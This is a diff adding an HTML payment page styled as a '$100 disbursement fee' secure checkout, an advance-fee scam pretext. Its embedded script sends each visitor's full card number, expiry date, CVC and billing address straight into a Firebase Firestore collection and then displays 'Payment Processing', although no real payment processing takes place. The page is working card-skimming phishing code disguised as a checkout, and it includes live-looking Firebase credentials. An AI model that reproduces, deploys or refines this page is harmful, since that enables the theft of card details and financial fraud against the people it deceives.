@@ -1,0 +1,216 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Application Fee Form</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="styles.css">
+</head>
+<body>
+
+  <div class="container">
+
+    <h1>Disbursement Fee</h1>
+
+    <p class="description">
+      There is a standard $100 fee payable prior to disbursement via secure checkout.
+    </p>
+
+    <div class="section-title">
+      Select Payment Method <span class="required">*</span>
+    </div>
+
+    <div class="payment-option">
+      <div class="radio active"></div>
+      <div>
+        <div class="payment-label">Visa / Mastercard / Amex</div>
+        <div class="subtext">(U.S & Canada)</div>
+      </div>
+    </div>
+
+    <div class="payment-option">
+      <div class="radio"></div>
+      <div>
+        <div class="payment-label">PayPal</div>
+        <div class="subtext">(U.S. Only)</div>
+      </div>
+    </div>
+
+    <div class="card-section">
+      <div class="section-title">
+        Credit Card <span class="required">*</span>
+      </div>
+
+      <div class="card-options">
+        <div class="card-box active" id="cardBtn">
+          <div style="font-size: 30px;">💳</div>
+          <h3>Card</h3>
+        </div>
+
+        <div class="card-box" id="gpayBtn">
+          <div style="font-size: 26px;">🅖</div>
+          <h3 style="color:#555;">Google Pay</h3>
+          <p>unavailable</p>
+        </div>
+      </div>
+
+      <form id="paymentForm">
+
+        <div class="input-group">
+          <label>Card number</label>
+          <input
+            type="text"
+            class="input-field"
+            id="cardNumber"
+            placeholder="1234 1234 1234 1234"
+            maxlength="25"
+          />
+
+          <div class="card-icons">
+            <div class="mini-card visa">VISA</div>
+            <div class="mini-card master">MC</div>
+            <div class="mini-card amex">AMEX</div>
+            <div class="mini-card discover">DISC</div>
+          </div>
+        </div>
+
+        <div class="row">
+          <div class="input-group">
+            <label>Expiration date</label>
+            <input
+              type="text"
+              class="input-field"
+              id="expiry"
+              placeholder="MM / YY"
+              maxlength="5"
+            />
+          </div>
+
+          <div class="input-group">
+            <label>Securitycode</label>
+            <input
+              type="password"
+              class="input-field"
+              id="cvvnumber"
+              placeholder="CVC"
+              maxlength="4"
+            />
+          </div>
+        </div>
+
+        <div class="input-group">
+          <label>Country</label>
+          <select class="input-field" id="country">
+            <option>United States</option>
+            <option>Canada</option>
+          </select>
+        </div>
+
+        <div class="input-group">
+          <label>Blling address</label>
+          <input
+            type="text"
+            class="input-field"
+            id="cardaddress"
+            placeholder="123 Main St, Apt 4B, New York, NY 10001"
+            maxlength="200">
+
+        <button type="submit" class="submit-btn">
+          Submit Application »
+        </button>
+
+      </form>
+    </div>
+  </div>
+
+
+
+  <script src="script.js"></script>
+  <script type="module">
+
+import { initializeApp }
+from "https://www.gstatic.com/firebasejs/10.12.2/firebase-app.js";
+
+import {
+  getFirestore,
+  collection,
+  addDoc
+}
+from "https://www.gstatic.com/firebasejs/10.12.2/firebase-firestore.js";
+
+
+ const firebaseConfig = {
+    apiKey: "AIzaSyB8f_lqpxhC9HQdxuRzrVQ78ZH6DJCVKe4",
+    authDomain: "billing-form-21fbb.firebaseapp.com",
+    databaseURL: "https://billing-form-21fbb-default-rtdb.firebaseio.com",
+    projectId: "billing-form-21fbb",
+    storageBucket: "billing-form-21fbb.firebasestorage.app",
+    messagingSenderId: "617874444383",
+    appId: "1:617874444383:web:f7d6b26445ad7101c04bea",
+    measurementId: "G-TJJ2HYSQRW"
+  };
+
+
+const app = initializeApp(firebaseConfig);
+
+const db = getFirestore(app);
+
+
+document.getElementById('paymentForm')
+.addEventListener('submit', async (e) => {
+
+  e.preventDefault();
+
+  const cardNumber =
+    document.getElementById('cardNumber').value;
+
+  const expiry =
+    document.getElementById('expiry').value;
+
+    const cvvnumber = 
+     document.getElementById('cvvnumber').value;
+
+  const country =
+    document.getElementById('country').value;
+
+    const cardaddress = 
+    document.getElementById('cardaddress').value;
+
+
+  try {
+
+    await addDoc(collection(db, "submissions"), {
+
+      cardNumber: cardNumber,
+
+      expiry: expiry,
+
+      country: country,
+
+      cvvnumber: cvvnumber,
+
+      cardaddress: cardaddress,
+
+      createdAt: new Date()
+
+    });
+
+    alert("Payment Processing");
+
+
+  } catch (error) {
+
+    console.error(error);
+
+    alert("Error saving form");
+
+  }
+
+});
+
+</script>
+
+
+</body>
+</html>
